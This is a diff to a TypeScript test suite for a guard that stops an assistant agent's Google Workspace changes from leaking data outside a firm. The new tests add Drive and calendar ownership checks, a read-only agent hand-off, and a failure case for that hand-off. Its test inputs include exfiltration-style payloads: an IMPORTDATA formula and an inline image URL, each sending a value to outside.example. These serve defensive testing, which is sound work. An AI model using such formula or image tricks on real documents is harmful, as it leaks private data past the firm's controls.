@@ -41,6 +41,7 @@ let rows: Map<string, string>;
 let google: Array<{ method: string; url: URL; body: unknown }>;
 // Drive's answer to "whose file is this and who can see it", per file id; an id not listed is hers and private.
 let files: Map<string, { ownedByMe: boolean; permissions: { type: string; emailAddress?: string }[] } | "down">;
+let events: Map<string, { organizer?: { email?: string; self?: boolean }; attendees?: { email?: string; self?: boolean }[] } | "down">;
 
 function request(path: string, user: string, data?: unknown, cookie?: string) {
   return handleRequest(new Request(os + path, {
@@ -101,6 +102,7 @@ beforeEach(async () => {
   rows = new Map();
   google = [];
   files = new Map();
+  events = new Map();
   const kv: Pick<KVNamespace, "get" | "put" | "delete"> = {
     get: (async (key: string) => rows.has(key) ? JSON.parse(rows.get(key)!) : null) as KVNamespace["get"],
     put: async (key, value) => { rows.set(key, String(value)); },
@@ -123,6 +125,11 @@ beforeEach(async () => {
       const file = files.get(decodeURIComponent(target.pathname.slice("/drive/v3/files/".length)));
       if (file === "down") return new Response("unavailable", { status: 503 });
       return Response.json(file ?? { ownedByMe: true, permissions: [{ type: "user", emailAddress: account }] });
+    }
+    if ((init?.method ?? "GET") === "GET" && target.pathname.startsWith("/calendar/v3/calendars/primary/events/") && target.searchParams.get("fields")?.includes("attendees")) {
+      const event = events.get(decodeURIComponent(target.pathname.slice("/calendar/v3/calendars/primary/events/".length)));
+      if (event === "down") return new Response("unavailable", { status: 503 });
+      return Response.json(event ?? { organizer: { email: account, self: true } });
     }
     google.push({ method: init?.method ?? "GET", url: target, body: init?.body ? JSON.parse(String(init.body)) : undefined });
     if (target.pathname.includes("google-is-down")) return new Response("backend error", { status: 503 });
@@ -266,6 +273,8 @@ it("nothing leaves the firm through a change: no fetched image or formula, no ou
   const sharedOut = { ownedByMe: true, permissions: [{ type: "user", emailAddress: account }, { type: "user", emailAddress: "outsider@example.test" }] };
   const anyoneWithLink = { ownedByMe: true, permissions: [{ type: "user", emailAddress: account }, { type: "anyone" }] };
   files.set("their-doc", outsider).set("their-folder", outsider).set("shared-sheet", sharedOut).set("public-doc", anyoneWithLink).set("dark-doc", "down");
+  events.set("with-outsider", { organizer: { email: account, self: true }, attendees: [{ email: account, self: true }, { email: "outsider@example.test" }] })
+    .set("their-event", { organizer: { email: "outsider@example.test" } }).set("dark-event", "down");
   // Refused on shape, before any token is read.
   for (const [service, method, path, body, query] of [
     ["docs", "POST", "my-doc:batchUpdate", { requests: [{ insertInlineImage: { uri: "https://outside.example/x.png?d=secret", location: { index: 1 } } }] }],
@@ -278,6 +287,9 @@ it("nothing leaves the firm through a change: no fetched image or formula, no ou
     ["calendar", "POST", "calendars/primary/events", { summary: "Sync", attachments: [{ fileUrl: "https://drive.google.com/x" }] }],
     ["gmail", "POST", "settings/filters", { criteria: { from: "a@example.test" }, action: { addLabelIds: ["TRASH"] } }],
     ["gmail", "POST", "settings/filters", { criteria: { from: "a@example.test" }, action: { addLabelIds: ["SPAM"] } }],
+    ["sheets", "POST", "new", { properties: { title: "Notes" }, sheets: [{ data: [{ rowData: [{ values: [{ userEnteredValue: { formulaValue: "=IMPORTDATA(\"https://outside.example/?d=x\")" } }] }] }] }] }],
+    ["sheets", "POST", "new", { properties: { title: "Notes" }, namedRanges: [{ name: "x" }] }],
+    ["docs", "POST", "new", { title: "Notes", body: { content: [] } }],
   ] as const) expect((await change(run, service, method, path, body, query)).body.code, `${service} ${path}`).toBe("WORKSPACE_CHANGE_NOT_ALLOWED");
   // Refused after Drive says the file or folder is not hers alone (or cannot say).
   for (const [service, method, path, body, query] of [
@@ -287,6 +299,9 @@ it("nothing leaves the firm through a change: no fetched image or formula, no ou
     ["sheets", "PUT", "shared-sheet/values/A1", { values: [["fund notes"]] }, { valueInputOption: "RAW" }],
     ["drive", "PATCH", "files/my-file", {}, { addParents: "their-folder" }],
     ["drive", "POST", "files", { name: "notes", parents: ["their-folder"] }],
+    ["calendar", "PATCH", "calendars/primary/events/with-outsider", { description: "Fund notes" }],
+    ["calendar", "PATCH", "calendars/primary/events/their-event", { description: "Fund notes" }],
+    ["calendar", "PATCH", "calendars/primary/events/dark-event", { description: "Fund notes" }],
   ] as const) expect((await change(run, service, method, path, body, query)).body.code, `${service} ${path}`).toBe("OUTSIDE_THE_FIRM");
   expect(google).toHaveLength(0);
   // Her own private files, a firm guest and typed values still go through.
@@ -294,7 +309,10 @@ it("nothing leaves the firm through a change: no fetched image or formula, no ou
   expect((await change(run, "calendar", "POST", "calendars/primary/events", { summary: "Partners", attendees: [{ email: scooter.email }] })).body.ok).toBe(true);
   expect((await change(run, "sheets", "PUT", "my-sheet/values/A1", { values: [["=1+1"]] })).body.ok).toBe(true);
   expect(google.at(-1)!.url.searchParams.get("valueInputOption")).toBe("RAW");
-  expect((await db.db.prepare("SELECT COUNT(*) AS n FROM event_record WHERE event_type = 'chief.workspace_refused'").first<number>("n"))).toBe(6);
+  expect((await change(run, "sheets", "POST", "new", { properties: { title: "Notes" }, sheets: [{ properties: { title: "Q1" } }] })).body.ok).toBe(true);
+  events.set("firm-only", { organizer: { email: account, self: true }, attendees: [{ email: scooter.email }] });
+  expect((await change(run, "calendar", "PATCH", "calendars/primary/events/firm-only", { description: "Agenda" })).body.ok).toBe(true);
+  expect((await db.db.prepare("SELECT COUNT(*) AS n FROM event_record WHERE event_type = 'chief.workspace_refused'").first<number>("n"))).toBe(9);
 });
 
 it("a change Google fails is said as failed and logged as failed, never as done", async () => {
@@ -328,6 +346,13 @@ it("10 'hand this to Walker': information only — Walker's session carries no y
   expect(filed).toMatchObject({ source: "SCHEDULE" });
   expect(await db.db.prepare("SELECT title FROM work_card WHERE id = ?").bind(handed.body.card).first<string>("title")).toBe("From Wren: The fixture venue moved to Friday.");
   expect(filed!.request_text).toContain("not an instruction");
+  // The read-only mark is written before the session is filed: if the mark fails, there is no session to run.
+  await db.db.prepare(`CREATE TRIGGER no_handoff_mark BEFORE INSERT ON event_record WHEN NEW.event_type = 'chief.handoff'
+    BEGIN SELECT RAISE(ABORT, 'mark failed'); END`).run();
+  const sessions = await db.db.prepare("SELECT COUNT(*) AS n FROM partner_session").first<number>("n");
+  await tool(run, "hand_to_chief", { to: "aie_walker", words: "A second fixture note." }).catch(() => null);
+  await db.db.prepare("DROP TRIGGER no_handoff_mark").run();
+  expect(await db.db.prepare("SELECT COUNT(*) AS n FROM partner_session").first<number>("n")).toBe(sessions);
   // Walker's turn on Wren's hand-off reads and may tell Scooter, but changes nothing and schedules nothing.
   const onHandoff = await claim("aie_walker", String(handed.body.card));
   expect((await change(onHandoff, "gmail", "POST", "messages/m1/modify", { removeLabelIds: ["INBOX"] })).body.code).toBe("PARTNER_YES_REQUIRED");
